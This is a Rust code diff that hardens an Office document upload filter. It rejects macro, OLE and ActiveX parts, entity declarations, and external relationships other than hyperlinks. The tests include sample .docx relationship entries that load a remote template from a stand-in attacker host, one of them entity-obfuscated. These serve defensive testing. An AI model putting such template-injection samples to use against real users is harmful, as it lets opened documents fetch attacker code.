@@ -23,8 +23,10 @@ pub(super) const LIMITS: Limits = Limits {
     uncompressed: 200 * 1024 * 1024,
     ratio: 100,
 };
-/// Bytes of `[Content_Types].xml` read, whatever the entry claims.
+/// Bytes of `[Content_Types].xml` or any `.rels` part read, whatever the entry claims.
 const MAX_CONTENT_TYPES: u64 = 64 * 1024;
+/// Aggregate budget across all `.rels` parts in one Office package (`seder-k9s.6`).
+const MAX_TOTAL_RELS_BYTES: u64 = 512 * 1024;
 
 /// Recognised package kinds, with their MIME type.
 pub(super) fn inspect(bytes: &[u8]) -> Option<&'static str> {
@@ -43,6 +45,7 @@ pub(super) fn inspect_with(bytes: &[u8], limits: Limits) -> Option<&'static str>
     }
     let mut total: u64 = 0;
     let mut names = HashSet::new();
+    let mut rels_parts: Vec<String> = Vec::new();
     for index in 0..archive.len() {
         let entry = archive.by_index(index).ok()?;
         if entry.encrypted() {
@@ -57,11 +60,46 @@ pub(super) fn inspect_with(bytes: &[u8], limits: Limits) -> Option<&'static str>
             return None;
         }
         let name = entry.name().ok()?.into_owned();
+        let lower = name.to_ascii_lowercase();
         // Macros in any Office flavour: the VBA project part, whatever its case.
-        if name.to_ascii_lowercase().ends_with("vbaproject.bin") {
+        if lower.ends_with("vbaproject.bin") {
             return None;
         }
+        // Embedded OLE binaries and ActiveX controls (`seder-k9s.6`): refused by product policy
+        // so uploaded Office attachments cannot carry embedded executable or OLE payloads.
+        if lower.contains("/embeddings/")
+            || lower.starts_with("embeddings/")
+            || lower.contains("/activex/")
+            || lower.starts_with("activex/")
+            || (lower.ends_with(".bin")
+                && (lower.contains("oleobject") || lower.contains("activex")))
+        {
+            return None;
+        }
+        if lower.ends_with(".rels") {
+            rels_parts.push(name.clone());
+        }
         names.insert(name);
+    }
+
+    // Refuse external relationships other than plain clickable web hyperlinks (`seder-k9s.6`):
+    // external templates (`attachedTemplate`), external frames, OLE links, and remote images
+    // auto-fetch when opened and are rejected by policy.
+    let mut rels_read: u64 = 0;
+    for rel_name in &rels_parts {
+        let entry = archive.by_name(rel_name).ok()?;
+        let mut text = String::new();
+        let n = entry
+            .take(MAX_CONTENT_TYPES)
+            .read_to_string(&mut text)
+            .ok()? as u64;
+        rels_read = rels_read.saturating_add(n);
+        if rels_read > MAX_TOTAL_RELS_BYTES {
+            return None;
+        }
+        if has_forbidden_external_relationship(&text) {
+            return None;
+        }
     }
 
     let content_types = read_content_types(&mut archive)?;
@@ -208,6 +246,36 @@ fn read_content_types<R: std::io::Read + std::io::Seek>(
         .read_to_string(&mut text)
         .ok()?;
     Some(text)
+}
+
+/// Returns `true` when an OOXML `.rels` document contains a DTD/entity declaration or any
+/// `<Relationship ... TargetMode="External">` whose `Type` is not a plain clickable hyperlink.
+fn has_forbidden_external_relationship(raw_xml: &str) -> bool {
+    let raw_lower = raw_xml.to_ascii_lowercase();
+    if raw_lower.contains("<!doctype") || raw_lower.contains("<!entity") {
+        return true;
+    }
+    let decoded = decode_xml_entities(raw_xml);
+    let lower = decoded.to_ascii_lowercase();
+    let mut cursor = lower.as_str();
+    while let Some(pos) = cursor.find("<relationship") {
+        cursor = &cursor[pos + "<relationship".len()..];
+        let Some(end) = cursor.find('>') else {
+            return true;
+        };
+        let attrs = &cursor[..end];
+        let is_external =
+            attrs.contains("targetmode=\"external\"") || attrs.contains("targetmode='external'");
+        if is_external {
+            let is_hyperlink = attrs.contains("/relationships/hyperlink\"")
+                || attrs.contains("/relationships/hyperlink'");
+            if !is_hyperlink {
+                return true;
+            }
+        }
+        cursor = &cursor[end + 1..];
+    }
+    false
 }
 
 #[cfg(test)]
@@ -512,6 +580,41 @@ mod tests {
         let bytes = writer.finish().unwrap().into_inner();
         assert_eq!(
             inspect(&bytes),
+            Some("application/vnd.openxmlformats-officedocument.wordprocessingml.document")
+        );
+    }
+
+    #[test]
+    fn refuses_external_templates_and_ole_parts_but_allows_plain_hyperlinks() {
+        // External attachedTemplate relationship must be refused (`seder-k9s.6`).
+        let external_template = docx(&[(
+            "word/_rels/settings.xml.rels",
+            br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/payload.dotm" TargetMode="External"/></Relationships>"#,
+        )]);
+        assert_eq!(inspect(&external_template), None);
+
+        // Entity-obfuscated TargetMode="External" must also be refused.
+        let obfuscated_external = docx(&[(
+            "word/_rels/settings.xml.rels",
+            br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/payload.dotm" TargetMode="&#69;xternal"/></Relationships>"#,
+        )]);
+        assert_eq!(inspect(&obfuscated_external), None);
+
+        // Embedded OLE binary part must be refused.
+        let ole_pkg = docx(&[("word/embeddings/oleObject1.bin", b"\xd0\xcf\x11\xe0")]);
+        assert_eq!(inspect(&ole_pkg), None);
+
+        // ActiveX part must be refused.
+        let activex_pkg = docx(&[("word/activeX/activeX1.xml", b"<ax/>")]);
+        assert_eq!(inspect(&activex_pkg), None);
+
+        // Ordinary clickable web hyperlinks remain allowed.
+        let hyperlink_pkg = docx(&[(
+            "word/_rels/document.xml.rels",
+            br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.org" TargetMode="External"/></Relationships>"#,
+        )]);
+        assert_eq!(
+            inspect(&hyperlink_pkg),
             Some("application/vnd.openxmlformats-officedocument.wordprocessingml.document")
         );
     }
